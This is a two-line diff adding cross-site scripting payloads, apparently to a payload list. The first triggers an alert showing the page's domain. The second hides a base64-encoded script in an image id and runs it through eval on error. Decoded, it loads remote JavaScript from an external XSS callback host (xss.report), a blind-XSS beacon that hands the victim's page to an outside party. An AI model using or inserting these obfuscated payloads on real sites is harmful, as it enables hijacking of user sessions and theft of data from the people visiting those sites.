@@ -1,0 +1,2 @@
+><img src=x onerror=alert(document.domain)>
+"><img src=x id=dmFyIGE9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgic2NyaXB0Iik7YS5zcmM9Ii8veHNzLnJlcG9ydC9zL0h1bnRlcjMxMyI7ZG9jdW1lbnQuYm9keS5hcHBlbmRDaGlsZChhKTs&#61; onerror=eval(atob(this.id))>
